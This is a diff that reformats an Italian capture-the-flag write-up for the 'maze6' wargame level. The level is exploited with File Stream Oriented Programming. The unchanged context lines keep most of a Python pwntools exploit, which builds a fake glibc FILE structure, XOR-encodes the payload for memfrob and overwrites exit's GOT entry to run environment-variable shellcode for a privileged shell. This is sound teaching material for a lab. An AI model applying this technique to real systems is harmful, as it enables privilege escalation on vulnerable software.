@@ -2,11 +2,9 @@ maze6 — File Stream Oriented Programming (FSOP)
 
 section .INTRODUZIONE
 
-;l'obiettivo della challenge maze6 è sfruttare una vulnerabilità di buffer overflow per alterare il comportamento di un programma che
-utilizza le funzioni della libreria standard C per la gestione dei flussi di output.
+;l'obiettivo della challenge maze6 è sfruttare una vulnerabilità di buffer overflow per alterare il comportamento di un programma che utilizza le funzioni della libreria standard C per la gestione dei flussi di output.
 
-;a differenza di un classico buffer overflow finalizzato alla sovrascrittura dell'indirizzo di ritorno, questa challenge permette di
-intervenire su un puntatore a struttura FILE, utilizzato successivamente da fprintf().
+;a differenza di un classico buffer overflow finalizzato alla sovrascrittura dell'indirizzo di ritorno, questa challenge permette di intervenire su un puntatore a struttura FILE, utilizzato successivamente da fprintf().
 
 ;l'approccio adottato consiste nel:
 
@@ -17,8 +15,7 @@ intervenire su un puntatore a struttura FILE, utilizzato successivamente da fpri
 - Sovrascrivere la GOT di exit con l'indirizzo di uno shellcode collocato in una variabile d'ambiente.
 - Ottenere una shell con i privilegi dell'utente successivo (tramite una setreuid16() esplicita nello shellcode, si veda section .SHELLCODE_NELLA_VARIABILE_D_AMBIENTE).
 
-;la tecnica utilizzata appartiene alla famiglia FSOP (File Stream Oriented Programming), che sfrutta la struttura interna degli oggetti
-FILE e il comportamento delle funzioni di gestione dei flussi di glibc.
+;la tecnica utilizzata appartiene alla famiglia FSOP (File Stream Oriented Programming), che sfrutta la struttura interna degli oggetti FILE e il comportamento delle funzioni di gestione dei flussi di glibc.
 
 section .NOTA
  
@@ -366,7 +363,7 @@ encoded = bytes(byte ^ 0x2a for byte in payload)
 il payload completo:
 
 >>> from pwn import p32, xor
->>> target = p32(0x0804b228)        # GOT_EXIT
+>>> target = p32(0x0804b228)        #GOT_EXIT
 >>> encoded = xor(target, 0x2a)
 >>> target.hex()
 '28b20408'
@@ -390,15 +387,15 @@ maze7
 import os
 from pwn import p32
 
-# --------------------------------------------------
+#--------------------------------------------------
 # CONFIGURAZIONE
-# --------------------------------------------------
+#--------------------------------------------------
 
 TARGET = b"/maze/maze6"
 FILENAME = b"/tmp/bz"
 
-BUF_ADDR = 0xffffd124       # da verificare in esecuzione
-HCF_ADDR = 0xffffdf37       # indirizzo della variabile HCF
+BUF_ADDR = 0xffffd124       #da verificare in esecuzione
+HCF_ADDR = 0xffffdf37       #indirizzo della variabile HCF
 
 GOT_EXIT = 0x0804b228
 
@@ -419,19 +416,19 @@ fake = bytearray(0x98)
 def put32(buf, offset, value):
     buf[offset:offset+4] = p32(value)
 
-# _flags: magic glibc, con i bit bassi azzerati (si veda la nota in
+#_flags: magic glibc, con i bit bassi azzerati (si veda la nota in
 # _Verifica_empirica_dei_campi sul perché 0xfbad0000 e non il valore reale 0xfbad3484).
 put32(fake, 0x00, 0xfbad0000)
 
-# Buffer di output controllato
+#buffer di output controllato
 prefix_len = len(FILENAME) + len(b" : ")
 write_base = GOT_EXIT - prefix_len
 
-put32(fake, 0x10, write_base)        # _IO_write_base
-put32(fake, 0x14, write_base)        # _IO_write_ptr
-put32(fake, 0x18, write_base + 400)  # _IO_write_end
+put32(fake, 0x10, write_base)        #_IO_write_base
+put32(fake, 0x14, write_base)        #_IO_write_ptr
+put32(fake, 0x18, write_base + 400)  #_IO_write_end
 
-# Campi della struttura FILE
+#campi della struttura FILE
 put32(fake, 0x34, CHAIN)
 put32(fake, 0x38, FILENO)
 put32(fake, 0x4c, LOCK)
@@ -439,12 +436,12 @@ put32(fake, 0x50, 0xffffffff)
 put32(fake, 0x54, 0xffffffff)
 put32(fake, 0x5c, WIDE_DATA)
 
-# Vtable autentica
+#vtable autentica
 put32(fake, 0x94, VTABLE)
 
-# --------------------------------------------------
+#--------------------------------------------------
 # COSTRUZIONE BUFFER
-# --------------------------------------------------
+#--------------------------------------------------
 
 payload = p32(HCF_ADDR) + bytes(fake)
 
@@ -457,21 +454,21 @@ payload += b"A" * (256 - len(payload))
 # del primo byte del buffer.
 payload += p32(BUF_ADDR + 4)
 
-# --------------------------------------------------
+#--------------------------------------------------
 # MEMFROB: XOR INVERSO
-# --------------------------------------------------
+#--------------------------------------------------
 
 encoded = bytes(byte ^ 0x2a for byte in payload)
 
-# strcpy non deve incontrare un NUL prima della fine.
+#strcpy non deve incontrare un NUL prima della fine.
 assert b"\x00" not in encoded
 
-# La stringa %s deve poter leggere l'indirizzo HCF.
+#la stringa %s deve poter leggere l'indirizzo HCF.
 assert b"\x00" not in p32(HCF_ADDR)
 
-# --------------------------------------------------
+#--------------------------------------------------
 # ESECUZIONE
-# --------------------------------------------------
+#--------------------------------------------------
 
 argv = [TARGET, FILENAME, encoded]
 
@@ -549,7 +546,6 @@ _Perché_glibc_accetta_il_flusso_alterato:
 
 ;questo è il motivo per cui la classe di vulnerabilità FSOP qui descritta, pur risalendo a tecniche note da tempo, resta rilevante anche su versioni di glibc che includono protezioni contro l'hijack classico della vtable: la primitiva sfruttata (scrittura diretta nel buffer di
 output in base a campi non verificati) è rimasta invariata.
-
 
 section .CONCLUSIONI
 
